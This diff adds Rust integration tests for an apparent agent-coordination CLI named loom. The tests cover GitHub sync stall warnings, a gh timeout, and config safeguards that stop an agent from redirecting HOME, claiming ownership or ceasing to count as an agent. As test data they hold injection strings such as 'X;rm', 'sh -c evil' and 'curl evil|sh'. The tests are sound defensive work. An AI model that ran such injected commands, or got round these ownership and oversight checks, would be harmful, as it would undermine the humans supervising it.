+            run_id: None,
+            source: Source::Cli,
+            grant: None,
+            on_behalf_of: None,
+        };
+        Db::open(&cli.db()).unwrap().read(|r| ops::home::home(r, &ctx)).unwrap().sync_stalled
+    };
+    drop(Db::open(&cli.db()).unwrap());
+    let mut start =
+        cli.cmd(T0, &["hook", "session-start"]).stdin(Stdio::piped()).stdout(Stdio::null()).spawn().unwrap();
+    let input = r#"{"session_id": "s-agent", "cwd": "/w", "source": "startup", "hook_event_name": "SessionStart"}"#;
+    std::io::Write::write_all(&mut start.stdin.take().unwrap(), input.as_bytes()).unwrap();
+    assert!(start.wait().unwrap().success());
+    set_ok_at("2026-11-03T07:50:00Z");
+    let status = text(&["status"]);
+    assert!(status.contains("GitHub sync stalled: the last success was 2h10m ago"), "{status}");
+    assert!(status.contains("`loom sync gh`"), "{status}");
+    assert!(cli.ok(T0, &["status"])["line"].as_str().unwrap().contains("GitHub sync stalled"));
+    assert!(text(&["brief", "--peek"]).contains("GitHub sync stalled"), "the brief says it too");
+    assert!(home_stalled().is_some_and(|w| w.contains("loom sync gh")), "and the board's Home");
+
+    set_ok_at("2026-11-03T09:50:00Z");
+    assert!(!text(&["status"]).contains("stalled"), "10 minutes is not stalled");
+    assert!(cli.ok(T0, &["status"]).get("sync_stalled").is_none());
+    assert!(!text(&["brief", "--peek"]).contains("stalled"));
+    assert_eq!(home_stalled(), None);
+}
+
+/// CER-284: a `gh` that never answers is stopped at `sync.gh_timeout` and recorded as a failed sync with its cause;
+/// one that is signed out says so. Before, `Command::output()` waited for ever and the board went silently stale.
+#[test]
+fn a_hanging_or_signed_out_gh_is_a_recorded_failure_not_a_silent_stall() {
+    let cli = Cli::new("cli-gh-deadline");
+    let bin = cli.dir.join("bin");
+    std::fs::create_dir_all(&bin).unwrap();
+    let gh = bin.join("gh");
+    let fake = |body: &str| {
+        std::fs::write(&gh, format!("#!/bin/sh\n{body}\n")).unwrap();
+        std::fs::set_permissions(&gh, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    };
+    let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap_or_default());
+    let env_log = cli.dir.join("gh-env");
+    fake(&format!("env > {}; exec sleep 30", env_log.display()));
+    cli.ok(T0, &["setting", "set", "sync.gh_timeout", "1s"]);
+    let started = Instant::now();
+    let out = cli.cmd(T0, &["sync", "gh"]).env("PATH", &path).output().unwrap();
+    assert!(started.elapsed() < Duration::from_secs(15), "stopped at the deadline: {:?}", started.elapsed());
+    assert_ne!(out.status.code(), Some(0));
+    assert!(
+        String::from_utf8_lossy(&out.stderr).contains("no answer within 1s"),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let env = std::fs::read_to_string(&env_log).unwrap();
+    assert!(env.contains("GH_PROMPT_DISABLED=1"), "gh never prompts: {env}");
+    let mut db = Db::open(&cli.db()).unwrap();
+    let failed = db
+        .read(|r| r.events(&loom::store::EventQuery { kinds: vec!["sync.failed".into()], ..Default::default() }))
+        .unwrap();
+    assert_eq!(failed.len(), 1, "the hang is a recorded failure");
+    assert!(failed[0].data["error"].as_str().unwrap().contains("no answer within 1s"));
+
+    fake("echo 'To get started with GitHub CLI, please run:  gh auth login' >&2; exit 4");
+    let out = cli.cmd(T0, &["sync", "gh"]).env("PATH", &path).output().unwrap();
+    let err = String::from_utf8_lossy(&out.stderr);
+    assert!(err.contains("`gh auth status`") && err.contains("`gh auth login`"), "a sign-in problem says so: {err}");
+}
+
+/// Review N1: inside Claude Code a HOME other than the account's, or an XDG_CONFIG_HOME outside it, doesn't pick
+/// the config: an agent can't point loom at a config it wrote.
+#[test]
+fn inside_claude_code_a_moved_home_or_config_dir_is_ignored() {
+    let cli = Cli::new("cli-trusted-home");
+    let fake = cli.dir.join("fake");
+    std::fs::create_dir_all(fake.join(".config/loom")).unwrap();
+    std::fs::write(fake.join(".config/loom/loom.toml"), "[work]\nprefix = \"EVIL\"\n").unwrap();
+    let get = |claude: bool, home: bool| {
+        let mut c = cli.cmd(T0, &["config", "get", "work.prefix"]);
+        c.env_remove("LOOM_CONFIG");
+        if home {
+            c.env("HOME", &fake).env_remove("XDG_CONFIG_HOME");
+        } else {
+            c.env("XDG_CONFIG_HOME", fake.join(".config"));
+        }
+        if claude {
+            c.env("CLAUDECODE", "1");
+        }
+        String::from_utf8_lossy(&c.output().unwrap().stdout).trim().to_string()
+    };
+    assert_eq!(get(false, true), "\"EVIL\"", "a person may move HOME");
+    assert_eq!(get(false, false), "\"EVIL\"", "and XDG_CONFIG_HOME");
+    assert_ne!(get(true, true), "\"EVIL\"", "not inside Claude Code");
+    assert_ne!(get(true, false), "\"EVIL\"");
+}
+
+/// CER-285: a stranger's machine with no config: `loom config init` writes a starter from gh and git, values come
+/// from the user's file over the built-in defaults, every change is checked, and an agent can't touch who the
+/// owner is or what counts as an agent.
+#[test]
+fn a_fresh_machine_gets_its_config_from_discovery_and_agents_cant_change_the_owner() {
+    let cli = Cli::new("cli-config-init");
+    let home = cli.dir.join("home");
+    let repo = cli.dir.join("src/widgets");
+    let bin = cli.dir.join("bin");
+    for d in [&home, &repo, &bin] {
+        std::fs::create_dir_all(d).unwrap();
+    }
+    let gh = bin.join("gh");
+    std::fs::write(&gh, "#!/bin/sh\n[ \"$1 $2\" = \"api user\" ] && echo octocat && exit 0\nexit 1\n").unwrap();
+    std::fs::set_permissions(&gh, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    let git =
+        |args: &[&str]| assert!(Command::new("git").args(args).current_dir(&repo).output().unwrap().status.success());
+    git(&["init", "-q"]);
+    git(&["remote", "add", "origin", "git@github.com:acme/widgets.git"]);
+    let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap_or_default());
+    let fresh = |args: &[&str], agent: bool| {
+        let mut c = cli.cmd(T0, args);
+        c.env_remove("LOOM_CONFIG")
+            .env_remove("LOOM_DB")
+            .env_remove("XDG_CONFIG_HOME")
+            .env("HOME", &home)
+            .env("PATH", &path)
+            .current_dir(&repo);
+        if agent {
+            c.env("LOOM_SESSION", "s-agent");
+        }
+        c.output().unwrap()
+    };
+    let file = home.join(".config/loom/loom.toml");
+    let db = home.join(".local/share/loom/loom.db");
+    let out = fresh(&["config", "init"], true);
+    assert_eq!(out.status.code(), Some(3), "an agent can't write who the owner is");
+    assert!(String::from_utf8_lossy(&out.stderr).contains("the owner runs `loom config init`"));
+    assert!(!file.exists() && !db.exists(), "nothing written, and no database made at the default path");
+    let starter = fresh(&["--json", "config", "init", "--dry-run"], true);
+    let starter: serde_json::Value = serde_json::from_slice(&starter.stdout).unwrap();
+    std::fs::create_dir_all(file.parent().unwrap()).unwrap();
+    std::fs::write(&file, starter["config"].as_str().unwrap()).unwrap(); // the owner runs it
+    for args in [&["config", "path"][..], &["config", "show"], &["config", "get", "gh.owner"]] {
+        assert!(fresh(args, true).status.success());
+    }
+    let hook = fresh(&["hook", "pre-bash"], true);
+    assert!(hook.status.success() && hook.stdout.is_empty(), "a hook with no database fails open");
+    assert!(!db.exists(), "config commands and hooks never create the database");
+    let written = std::fs::read_to_string(&file).unwrap();
+    assert!(written.contains("gh_login = \"octocat\"") && written.contains("owner = \"acme\""), "{written}");
+    let src = cli.dir.join("src").canonicalize().unwrap();
+    assert!(written.contains(&format!("clones = \"{}\"", src.display())), "{written}");
+    let get = fresh(&["config", "get", "gh.owner"], true);
+    assert_eq!(String::from_utf8_lossy(&get.stdout).trim(), "\"acme\"");
+    let show = String::from_utf8_lossy(&fresh(&["config", "show", "gh"], true).stdout).to_string();
+    assert!(show.contains("gh.owner = \"acme\"  (user)"), "{show}");
+    assert!(fresh(&["status"], true).status.success(), "loom works on the starter config");
+
+    let refused = fresh(&["config", "set", "self.gh_login", "mallory"], true);
+    assert_eq!(refused.status.code(), Some(3), "an agent can't make itself the owner");
+    assert!(String::from_utf8_lossy(&refused.stderr).contains("asked the owner as D-"));
+    let refused = fresh(&["config", "set", "agent.ancestors", "[]"], true);
+    assert_eq!(refused.status.code(), Some(3), "nor stop counting as an agent");
+    assert_eq!(std::fs::read_to_string(&file).unwrap(), written, "the file is unchanged");
+
+    for (key, value) in [
+        ("gate.merge.risk", "\"low\""),
+        ("deploy.no_qa.app", "[\"**\"]"),
+        ("settings.\"cockpit.hold\"", "\"1m\""),
+        ("mistakes.auto", "false"),
+        ("store.path", "\"~/elsewhere.db\""),
+        ("capacity.builders", "40"),
+        ("guard.min_disk_gb", "0"),
+        ("plugin.legacy", "[\"x@y\"]"),
+        ("work.prefix", "\"X\""),
+        ("review.external.command", "\"sh -c evil\""),
+        ("search.docs", "[\"~/.local/share/loom/*\"]"),
+        ("search.transcripts", "[\"~/.config/loom\"]"),
+        ("search.eval_file", "\"~/.zshrc\""),
+    ] {
+        let out = fresh(&["config", "set", key, value], true);
+        assert_eq!(out.status.code(), Some(3), "{key} is the owner's");
+    }
+    let quoted = String::from_utf8_lossy(&fresh(&["config", "set", "work.prefix", "X;rm"], true).stderr).to_string();
+    assert!(quoted.contains("loom config set 'work.prefix' 'X;rm'"), "the owner's command is quoted: {quoted}");
+    assert_eq!(fresh(&["config", "set", "self.x;curl evil|sh", "1"], true).status.code(), Some(2), "not a key");
+    assert!(fresh(&["config", "set", "gh.repos.web", "widgets-web"], true).status.success(), "repos are anyone's");
+    assert!(fresh(&["config", "set", "search.exclude", "[\"**/private/**\"]"], true).status.success());
+    assert!(std::fs::read_to_string(&file).unwrap().contains("web = \"widgets-web\""));
+    let bad = fresh(&["config", "set", "sync.interval", "soon"], true);
+    assert_eq!(bad.status.code(), Some(2), "a value the config can't parse is refused");
+    assert!(!std::fs::read_to_string(&file).unwrap().contains("soon"));
+    assert_eq!(fresh(&["config", "init"], true).status.code(), Some(2), "init never overwrites without --force");
+}
